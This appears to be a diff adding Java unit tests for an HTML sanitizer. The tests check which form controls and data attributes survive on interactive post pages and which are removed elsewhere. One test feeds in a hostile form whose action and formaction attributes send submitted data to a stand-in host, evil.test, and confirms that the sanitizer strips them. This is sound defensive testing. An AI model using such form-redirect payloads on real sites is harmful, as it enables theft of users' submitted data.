@@ -609,4 +609,88 @@ class SafeHtmlTests {
 		assertThat(clean).contains("#hero").contains("<svg viewBox").contains("youtube-nocookie.com")
 			.contains("main() { println(\"oi\") }");
 	}
+
+	@Test
+	void kofInteractiveControlsSurviveThePageSanitizer() {
+		// O quadro interativo do post: a pagina do autor tem botao, campo, selecao, area de texto e
+		// rotulo, todos ligados pelo `ui` ao estado do script. Sem eles o quadro nao tem o que clicar.
+		String clean = SafeHtml.sanitizePageHtml("""
+			<form data-kof-id="f"><fieldset><legend>Cadastro</legend>
+			<label for="nome">Nome</label><input id="nome" data-kof-id="nome" type="text" placeholder="seu nome" required>
+			<select data-kof-id="cor" name="cor"><optgroup label="quentes"><option value="r">Red</option></optgroup></select>
+			<textarea data-kof-id="bio" rows="3" maxlength="80"></textarea>
+			<button data-kof-id="ok" type="submit" aria-pressed="false">Enviar</button>
+			<meter value="0.5" min="0" max="1"></meter><progress value="1" max="2"></progress>
+			<output for="nome">-</output><datalist id="d"></datalist>
+			</fieldset></form>
+			<div data-kof-grupo="abas" aria-live="polite" role="status"></div>
+			""");
+
+		for (String tag : new String[] { "form", "fieldset", "legend", "label", "input", "select", "optgroup",
+				"option", "textarea", "button", "meter", "progress", "output", "datalist" }) {
+			assertThat(clean).contains("<" + tag);
+		}
+		assertThat(clean).contains("data-kof-id=\"nome\"").contains("data-kof-grupo=\"abas\"")
+			.contains("aria-live=\"polite\"").contains("aria-pressed=\"false\"").contains("placeholder=\"seu nome\"")
+			.contains("required").contains("rows=\"3\"").contains("maxlength=\"80\"").contains("for=\"nome\"");
+	}
+
+	@Test
+	void kofFormDoesNotPointAnywhere() {
+		// O envio do formulario do autor e evento do quadro (a CSP barra a navegacao); nenhum
+		// atributo que faça o formulario ir para fora — nem o `form` que tira o controle do form.
+		String clean = SafeHtml.sanitizePageHtml("""
+			<form action="https://evil.test/coletar" method="post" enctype="text/plain" target="_top"
+			  data-kof-id="f"><input type="text" formaction="https://evil.test/x" form="outro"><button type="submit" formaction="https://evil.test/y">ok</button></form>
+			""");
+
+		assertThat(clean).doesNotContain("evil.test").doesNotContain("action=").doesNotContain("method=")
+			.doesNotContain("enctype=").doesNotContain("target=").doesNotContain("srcdoc").doesNotContain(" on");
+	}
+
+	@Test
+	void kofControlTypesAreAllowlisted() {
+		// `type=file` abre o seletor de arquivos do sistema e o quadro nao tem como enviar nada; o que
+		// nao e tipo de controle conhecido sai inteiro como o navegador faria com um tipo invalido.
+		String clean = SafeHtml.sanitizePageHtml("""
+			<input data-kof-id="arquivo" type="file"><input data-kof-id="x" type="image">
+			<input type="FILE" data-kof-id="maiusculo"><input type="checkbox" data-kof-id="caixa">
+			<button type="button" data-kof-id="b">b</button><button type="menubar" data-kof-id="c">c</button>
+			""");
+
+		assertThat(clean).doesNotContain("file").doesNotContain("image").doesNotContain("menubar");
+		assertThat(clean).contains("type=\"checkbox\"").contains("type=\"button\"");
+	}
+
+	@Test
+	void controlElementsStayOutOfEveryOtherSurface() {
+		// A permissao dos controles e da PAGINA do Kof interativo. A bio do perfil e o projeto nao
+		// ganham formularios so porque o quadro ganhou.
+		String html = "<p>antes</p><form data-kof-id=\"f\"><input type=\"text\"><button>ok</button></form>"
+			+ "<p>depois</p>";
+
+		for (String fora : new String[] { SafeHtml.sanitizeProfileHtml(html), SafeHtml.sanitizeProjectHtml(html),
+				SafeHtml.sanitizeBlogHtml(html) }) {
+			assertThat(fora).contains("antes").contains("depois").doesNotContain("<form").doesNotContain("<input")
+				.doesNotContain("<button");
+		}
+		// A pagina do post e a que tem quadro: la os controles ficam, com os `data-*` do script.
+		assertThat(SafeHtml.sanitizePageHtml(html)).contains("<form data-kof-id=\"f\">").contains("<input");
+	}
+
+	@Test
+	void kofDataAttributesFollowTheirOwnElement() {
+		// Regressao: a devolucao dos `data-*` alinhava as arvores lado a lado, e a limpeza que troca
+		// tag por texto (aqui o `<meta>`, que fica de fora) desalinhava a lista — o `data-kof-id` da
+		// `<form>` caia no `<p>` seguinte e o `ui` nao achava o formulario.
+		String clean = SafeHtml.sanitizePageHtml("""
+			<!doctype html><html><head><meta charset="utf-8"></head><body>
+			<form data-kof-id="cadastro"><input data-kof-id="email" type="email"></form>
+			<p data-kof-id="aviso" role="status"></p>
+			<script type="text/kof">main() { ui.onSubmit("cadastro", () -> {}) }</script>
+			""");
+
+		assertThat(clean).contains("<form data-kof-id=\"cadastro\"><input data-kof-id=\"email\"")
+			.contains("<p role=\"status\" data-kof-id=\"aviso\">");
+	}
 }
